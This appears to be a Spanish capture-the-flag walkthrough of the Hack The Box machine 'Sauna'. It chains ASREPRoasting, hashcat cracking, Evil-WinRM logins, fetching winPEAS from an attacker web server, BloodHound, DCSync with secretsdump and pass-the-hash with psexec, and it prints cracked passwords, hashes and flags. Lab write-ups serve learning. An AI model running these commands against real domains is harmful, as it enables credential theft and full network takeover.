@@ -1,0 +1,248 @@
+IP > 10.129.107.89
+
+1️⃣ Enumerar los servicios con NMAP
+
+    sudo nmap -sVC 10.129.107.89 -Pn
+
+        PORT     STATE SERVICE       VERSION
+        53/tcp   open  domain        Simple DNS Plus
+        80/tcp   open  http          Microsoft IIS httpd 10.0
+        | http-methods: 
+        |_  Potentially risky methods: TRACE
+        |_http-title: Egotistical Bank :: Home
+        88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2026-11-27 19:52:49Z)
+        135/tcp  open  msrpc         Microsoft Windows RPC
+        139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+        389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: EGOTISTICAL-BANK.LOCAL, Site: Default-First-Site-Name)
+        445/tcp  open  microsoft-ds?
+        464/tcp  open  kpasswd5?
+        593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+        636/tcp  open  tcpwrapped
+        3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: EGOTISTICAL-BANK.LOCAL, Site: Default-First-Site-Name)
+        3269/tcp open  tcpwrapped
+        5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+        |_http-title: Not Found
+
+    La salida de Nmap revela que se trata de un controlador de dominio para el dominio egotistical-bank.local.
+
+    Internet Information Services (IIS) y LDAP se están ejecutando en sus respectivos puertos predeterminados (80 y 389), y es posible realizar una enumeración más detallada de los mismos.
+
+2️⃣ Enumerar LDAP
+
+    Usaremos la herramienta windapsearch
+
+        ./windapsearch.py -d egotistical-bank.local --dc-ip 10.129.107.89 -U
+
+    Observamos que se permiten las vinculaciones anónimas. Sin embargo, esto no devuelve ningún objeto del dominio.
+
+    También podemos probar a utilizar GetADUsers.py de Impacket, pero esto tampoco devuelve ninguna información útil.
+
+        python3 /usr/share/doc/python3-impacket/examples/GetADUsers.py egotistical-bank.local/ -dc-ip 10.129.107.89 -debug 
+                    
+            Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies 
+
+            [+] Impacket Library Installation Path: /usr/lib/python3/dist-packages/impacket
+            [+] Connecting to 10.129.107.89, port 389, SSL False, signing True
+            [*] Querying 10.129.107.89 for information about domain.
+            Name                  Email                           PasswordLastSet      LastLogon           
+            --------------------  ------------------------------  -------------------  -------------------
+            [+] Search Filter=(&(sAMAccountName=*)(mail=*)(!(UserAccountControl:1.2.840.113556.1.4.803:=2)))
+
+3️⃣ Enumerar con SMB
+
+    smbclient puede utilizarse para enumerar recursos compartidos. 
+    
+        smbclient -L \\\\10.129.107.89 -N
+
+            Anonymous login successful
+
+                    Sharename       Type      Comment
+                    ---------       ----      -------
+            Reconnecting with SMB1 for workgroup listing.
+            do_connect: Connection to 10.129.107.89 failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)
+            Unable to connect with SMB1 -- no workgroup available
+    
+    El inicio de sesión anónimo se realiza correctamente, pero no se devuelve ningún recurso compartido.
+
+4️⃣ Abrir la web en el navegador
+
+    Añadir a /etc/hosts el dominio
+
+        10.129.107.89  sauna.htb
+
+    Abrir la ruta http://sauna.htb en el navegador
+
+    Al acceder al sitio web a través de un navegador, se muestra la página de un banco. El complemento Wappalyzer no identifica ninguna tecnología vulnerable.
+
+5️⃣ Escanear la web con FFuZ para revelar archivos y directorios comunes
+
+    usr/bin/ffuf -w /usr/share/wordlists/dirb/common.txt -u http://sauna.htb/FUZZ
+
+    Revela directorios, pero nada interesante. 
+
+6️⃣ Acceder a about.html y desplazarse hacia abajo, se observa una sección que contiene los nombres completos de algunos empleados del banco.
+
+    unames.txt
+
+        Fergus Smith
+        Shaun Coins
+        Hugo Bear
+        Bowie Taylor
+        Sophie Driver
+        Steven Kerb
+
+    Podemos utilizar una herramienta como Username Anarchy para generar diversas combinaciones de nombres de usuario a partir de los nombres completos. 
+    
+    Tras guardar los nombres completos en un archivo de texto, ejecutamos el script.
+
+        /home/kali/username-anarchy/username-anarchy --input-file fullnames.txt --select-format first,flast,first.last,firstl > unames.txt
+
+    Mediante nuestra lista de nombres de usuario comunes, podemos comprobar si la preautenticación de Kerberos está deshabilitada para alguno de ellos. 
+    La preautenticación de Kerberos es una medida de seguridad que ofrece protección frente a ataques de adivinación de contraseñas. 
+    En algunos casos, ciertas aplicaciones requieren que esta configuración esté habilitada para su cuenta de servicio (por ejemplo, Alfresco).
+
+    Cuando no se exige la preautenticación, es posible enviar directamente una solicitud de autenticación ficticia. 
+    El Centro de Distribución de Claves (KDC, por sus siglas en inglés) del Controlador de Dominio examinará la solicitud de servicio de autenticación (AS-REQ), verificará la información del usuario y devolverá un «Ticket Granting Ticket» (TGT) cifrado. 
+    El TGT contiene datos (la marca de tiempo) cifrados mediante el hash NTLM de la cuenta correspondiente. 
+    A partir de esto, se puede obtener un hash que, a su vez, puede someterse a un ataque de fuerza bruta sin conexión (offline) con el fin de revelar la contraseña en texto plano.
+
+7️⃣ Ataque ASREPRoasting
+
+    Mediante la herramienta GetNPUser de Impacket, podemos intentar un ataque de tipo ASREPRoasting con el fin de extraer un hash de cuentas de usuario que no requieren preautenticación. 
+    Es posible ejecutar este ataque —y recorrer los nombres de usuario contenidos en el archivo unames.txt— mediante un sencillo comando de bash.
+
+        while read p; do /usr/share/doc/python3-impacket/examples/GetNPUsers.py egotistical-bank.local/"$p" -request -no-pass -dc-ip 10.129.107.89 >> hash.txt; done < unames.txt
+
+            [*] Getting TGT for fsmith
+            $krb5asrep$23$fsmith@EGOTISTICAL-BANK.LOCAL:43cf048fbfcd5642d25ab8bc6b35c77a$c63a10f005e16af5771ef4c8feb7162e1a0a6a5a70467eedef129cec13b13183a6913e044245dceccefab060ef3f683056937a8f8b1a2bf0cb48358fdce1709a3693f688eb9f1771fdc845e974609466276f4e402a27e8843ddb31ace7c1deb92bb70613c0558d2eb79a26a94680c176554372e05e48f59bb3ca9f2330f84120e24b6b5169fa17abd463a17608af1d34fe97668021c7c083a80b3dfc17ec7454b9300e22fe0d254c21e5869863866a0bea8dc3abea8f18177d000657c7e7884bf864fd2c6acdc24159441b86885e31b9255ec9e413de24c4a72debe3d16aee409a1519b3d53da415eabda56c189d23e38bf68d5b17012618e22026c376595315
+
+    GetNPUsers.py devuelve un hash para el usuario fsmith.
+
+8️⃣ Usar hashcat para realizar un ataque de fuerza bruta contra la contraseña
+
+    Podemos guardar el hash en un archivo y determinar el modo de hash correcto para ASREPRoasting.
+
+        hashcat --help | grep Kerberos
+
+    Elegimos Kerberos 5 AS-REP etype 23, es decir, el modo 18200. A continuación, ejecutamos hashcat especificando este modo y el diccionario rockyou.txt.
+
+        hashcat -m 18200 hash.txt -o pass.txt /usr/share/wordlists/rockyou.txt --force
+
+    Después de unos segundos, se descubre la contraseña 
+
+        <SNIP>... Thestrokes23
+
+9️⃣ Con las credenciales obtenidas, podemos intentar iniciar sesión mediante WinRM (puerto 5985). 
+ 
+    Windows Remote Management (WinRM) es un protocolo de gestión remota integrado de forma nativa en Windows, el cual suele estar habilitado para los usuarios que necesitan administrar sistemas de manera remota. 
+    Podemos utilizar evilwinrm para conectarnos al sistema remoto.
+
+        User > fsmith
+        Pass > Thestrokes23
+
+    evil-winrm -i 10.129.107.89 -u fsmith -p 'Thestrokes23'
+
+1️⃣0️⃣ Obtenemos la user.txt
+
+    3b0566655e66e3b54f2b08453bfb9640
+
+1️⃣1️⃣ Escalada de Privilegios 
+
+    Se puede usar un script como WinPEAS para enumera las tareas de enumeración. 
+
+    Copiar a la ruta acual el script WinPEAS y subirlo usando el comando "upload winPEASx64.exe".
+
+    Si no funciona, se subirá ejecutando en una terminal el listener python3 -m http.server 8000 y en la terminal de Windows lo siguiente: 
+
+        iwr http://10.10.14.79:8000/winPEAS.exe -OutFile C:\Users\FSmith\Documents\winPEAS.exe
+    
+    Desde nuestra sesión actual de WinRM, ejecutamos el script: 
+
+        .\winPEAS.exe
+
+            ╔══════════╣ Looking for AutoLogon credentials (T1552.002)
+                Plaintext AutoLogon password found in Winlogon registry values
+                DefaultDomainName             :  EGOTISTICALBANK
+                DefaultUserName               :  EGOTISTICALBANK\svc_loanmanager
+                DefaultPassword               :  Moneymakestheworldgoround!
+
+    El script revela que el usuario EGOTISTICALBANK\svc_loanmanager ha sido configurado para iniciar sesión automáticamente, y que esta cuenta tiene la contraseña «Moneymakestheworldgoround!». 
+    El examen de C:\Users\ confirma que el usuario svc_loanmgr —con un nombre similar— ha iniciado sesión de forma local.
+
+    El comando net user svc_loanmgr revela que este usuario también forma parte del grupo Remote Management Users. Utiliza evil-winrm de nuevo para iniciar sesión como este nuevo usuario.
+
+1️⃣2️⃣ Iniciar sesión con el usuario svc_loanmgr
+
+    User > svc_loanmgr
+    Pass > Moneymakestheworldgoround!
+
+        evil-winrm -i 10.129.107.89 -u svc_loanmgr -p 'Moneymakestheworldgoround!'
+
+1️⃣3️⃣ Usar Bloodhound para enumerar y visualizar el dominio de Active Directory así como para identificar posibles cadenas de ataque que nos permitan elevar nuestros privilegios en el dominio. 
+
+    El ingestor «bloodhoundpython» puede emplearse para recopilar datos de Active Directory de forma remota. Posteriormente, podemos ejecutar Bloodhound para visualizar las rutas de ataque disponibles.
+
+        bloodhound-python -u svc_loanmgr -p Moneymakestheworldgoround! -d EGOTISTICAL-BANK.LOCAL -ns 10.129.107.89 -c All
+
+            -rw-rw-r--  1 kali kali     4217 nov 30 13:49 20261130134859_computers.json
+            -rw-rw-r--  1 kali kali    25288 nov 30 13:49 20261130134859_containers.json
+            -rw-rw-r--  1 kali kali     3601 nov 30 13:49 20261130134859_domains.json
+            -rw-rw-r--  1 kali kali     6100 nov 30 13:49 20261130134859_gpos.json
+            -rw-rw-r--  1 kali kali    83554 nov 30 13:49 20261130134859_groups.json
+            -rw-rw-r--  1 kali kali     1975 nov 30 13:49 20261130134859_ous.json
+            -rw-rw-r--  1 kali kali    16286 nov 30 13:49 20261130134859_users.json
+
+1️⃣4️⃣ Ahora abrir neo4j y bloodhound
+
+        neo4j console
+
+    A continuación, escribe «bloodhound» para acceder a la interfaz de usuario de BloodHound. Cuando bloodhound-python haya terminado, comprime los archivos en un archivo ZIP y súbelo.
+
+        zip info.zip *.json
+
+    Arrancamos bloodhound
+
+        bloodhound-start
+
+    Y abrimos el navegador
+
+        http://127.0.0.1:8080/ui/explore
+
+    Importamos el zip que hemos creado
+
+        Quick Upload
+
+    Los datos de BloodHound constan de nodos que representan entidades (principals) y otros objetos en Active Directory, así como de aristas (edges), que son vínculos que representan algún tipo de control o privilegios entre objetos. 
+    En la pestaña «Queries» (Consultas), haz clic en «Find Principals with DCSync Rights» (Buscar entidades con privilegios DCSync). 
+    Observamos que el nodo SVC_LOANMGR@EGOTISTICAL-BANK.LOCAL está conectado con el nodo EGOTISTICAL-BANK.LOCAL mediante la arista «GetChangesAll».
+
+    En el apartado de CYPHER introducimos la siguiente query:
+
+        MATCH (u:User {name: "SVC_LOANMGR@EGOTISTICAL-BANK.LOCAL"})-[r]->(d:Domain)
+        WHERE type(r) IN ["GetChanges", "GetChangesAll", "GetChangesInFilteredSet"]
+        RETURN u, r, d
+
+    Y en la pestaña general del nodo "GetChangesAll" observamos que svc_loanmgr es capaz de extraer hashes de contraseñas del controlador de dominio mediante un ataque DCSync.
+
+1️⃣5️⃣ Utilizaremos secretsdump.py de Impacket para llevar a cabo este ataque
+
+    Este script revelará los hashes NTLM de todos los usuarios del dominio, utilizando privilegios de replicación. 
+    Ejecuta el siguiente comando para extraer el hash de la contraseña del administrador principal del dominio.
+
+        python3 /home/kali/impacket/examples/secretsdump.py egotistical-bank/svc_loanmgr@10.129.107.89 -just-dc-user Administrator
+
+    Introducimos la contraseña de svc_loanmgr que es Moneymakestheworldgoround! y nos devuelve lo siguiente: 
+
+        Administrator:500:aad3b435b51404eeaad3b435b51404ee:823452073d75b9d1cf70ebdf86c7f98e:::
+
+    Tras haber extraído con éxito el hash del administrador, podemos llevar a cabo un ataque «Pass the Hash» utilizando `psexec.py` de Impacket y el hash obtenido, para así conseguir una shell con privilegios de SYSTEM.
+
+1️⃣6️⃣ Ataque «Pass the Hash» utilizando `psexec.py`
+
+    psexec.py egotistical-bank.local/administrator@10.129.107.89 -hashes 823452073d75b9d1cf70ebdf86c7f98e:823452073d75b9d1cf70ebdf86c7f98e
+
+    Y tendremos permisos de Administrador
+
+1️⃣7️⃣ Obtener root.txt
+
+    8d582b79683cfa502ef9a1b8518719bc
